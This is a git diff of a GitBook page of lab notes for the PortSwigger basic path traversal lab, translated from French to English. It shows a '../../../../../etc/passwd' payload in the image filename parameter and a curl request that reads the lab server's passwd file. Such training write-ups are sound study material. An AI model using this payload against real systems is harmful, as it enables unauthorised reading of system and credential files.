@@ -1,17 +1,36 @@
 ---
+description: >-
+  Basic Path Traversal notes for PortSwigger Web Security Academy labs, including exploitation workflow, payload testing, Burp Suite validation, and remediation context.
 icon: folder-tree
+layout:
+  width: default
+  title:
+    visible: true
+  description:
+    visible: false
+  tableOfContents:
+    visible: true
+  outline:
+    visible: true
+  pagination:
+    visible: false
+  metadata:
+    visible: true
+  tags:
+    visible: true
+  actions:
+    visible: true
 ---
+# Basic Path Traversal
 
-# Path traversal – Cas simple
-
-### File path traversal, simple case
+### File Path Traversal, Simple Case
 
 {% embed url="https://portswigger.net/web-security/file-path-traversal/lab-simple" %}
 
-Ce laboratoire présente une vulnérabilité de _path traversal_ lors de l’affichage des images de produits.\
-Pour le résoudre, il suffit d’accéder au contenu du fichier **/etc/passwd**.
+This lab presents a vulnerability of  path traversal  when displaying product images. \
+To resolve this, simply access the contents of the **/etc/passwd** file.
 
-On constate que les images sont chargées via un paramètre **filename** :
+The images are loaded using a **filename** parameter:
 
 ```bash
 /image?filename=53.jpg
@@ -19,13 +38,13 @@ On constate que les images sont chargées via un paramètre **filename** :
 
 <figure><img src="../../.gitbook/assets/image (249).png" alt=""><figcaption></figcaption></figure>
 
-En remplaçant ce nom de fichier par une séquence permettant de remonter dans l’arborescence, on peut cibler des fichiers système :
+By replacing this filename with a sequence that allows you to go back to the tree, you can target system files:
 
 ```bash
 /image?filename=../../../../../etc/passwd
 ```
 
-Exemple avec **curl** :
+Example with **curl**:
 
 {% code overflow="wrap" %}
 ```bash
@@ -33,6 +52,6 @@ curl 'https://0ae100b3030baaee8586042900fd00e8.web-security-academy.net/image?fi
 ```
 {% endcode %}
 
-Ce payload permet d'afficher le contenu du fichier _passwd_, validant ainsi le laboratoire.
+This payload displays the contents of the  passwd  file, thereby validating the lab.
 
 <figure><img src="../../.gitbook/assets/image (250).png" alt=""><figcaption></figcaption></figure>
